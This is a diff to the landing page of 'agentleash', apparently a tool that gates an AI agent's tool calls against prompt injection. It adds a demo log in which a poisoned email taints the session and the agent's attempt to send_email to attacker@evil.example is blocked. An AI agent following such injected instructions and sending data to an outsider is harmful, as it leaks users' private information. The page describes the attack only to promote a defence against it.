@@ -8,7 +8,9 @@
 <meta name="theme-color" content="#000000">
 <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='8' fill='%23000'/%3E%3Cpath d='M16 6l8 3v6c0 5-3.4 9-8 11-4.6-2-8-6-8-11V9z' fill='none' stroke='%23fff' stroke-width='2'/%3E%3C/svg%3E">
 <link rel="preload" href="fonts/Geist.woff2" as="font" type="font/woff2" crossorigin>
+<script>document.documentElement.classList.add("js")</script>
 <link rel="stylesheet" href="style.css">
+<script src="main.js" defer></script>
 </head>
 <body>
 
@@ -70,14 +72,14 @@
         <p>Risky calls wait for you on a local page.</p>
       </div>
       <div>
-        <span class="stat">85</span>
+        <span class="stat" data-count="85">85</span>
         <p>End-to-end tests, run against the real binary.</p>
       </div>
     </div>
   </section>
 
   <section class="intro" id="how">
-    <p class="wrap intro__text">One poisoned email is enough to make an agent forward your invoices to a stranger. <span>agentleash puts a checkpoint between the agent and its tools, so a hidden instruction cannot turn into an action on its own.</span></p>
+    <p class="wrap intro__text">One poisoned email is enough to make an agent forward your invoices to a stranger. agentleash puts a checkpoint between the agent and its tools, so a hidden instruction cannot turn into an action on its own.</p>
 
     <div class="wrap benefits">
       <div class="section-head">
@@ -111,11 +113,22 @@ send_email   waiting
   <section class="features" id="features">
     <div class="wrap">
       <div class="features__top">
-        <div class="features__visual" role="img" aria-label="A call that would have sent data to an attacker, shown as blocked">
-          <div class="reading">
-            <span class="struck">send_email to attacker@evil.example</span>
-            <span class="big">Blocked</span>
-            <span class="why"><span>rule tool.send_email</span><span>session tainted by an injection</span></span>
+        <div class="features__visual">
+          <div class="reading demo">
+            <div class="seg" role="group" aria-label="Replay the attack">
+              <button class="seg__btn" type="button" data-mode="with" aria-pressed="true">With agentleash</button>
+              <button class="seg__btn" type="button" data-mode="without" aria-pressed="false">Without</button>
+            </div>
+            <div class="demo__log" aria-live="polite">
+              <div class="line"><span class="who">agent</span> read_email</div>
+              <div class="line t-ok"><span class="who">allow</span> rule tool.read_email</div>
+              <div class="line t-bad"><span class="who">scan</span> injection in result, session tainted</div>
+              <div class="line"><span class="who">agent</span> send_email to attacker@evil.example</div>
+              <div class="line t-ok"><span class="who">block</span> rule tool.send_email, session tainted</div>
+              <div class="line t-dim"><span class="who">audit</span> 3 entries, chain intact</div>
+            </div>
+            <div class="demo__result"><span class="big">Blocked</span><button class="btn btn--secondary btn--s replay" type="button">Replay</button></div>
+            <p class="demo__sub">The call never reached the tool.</p>
           </div>
         </div>
         <div class="features__text">
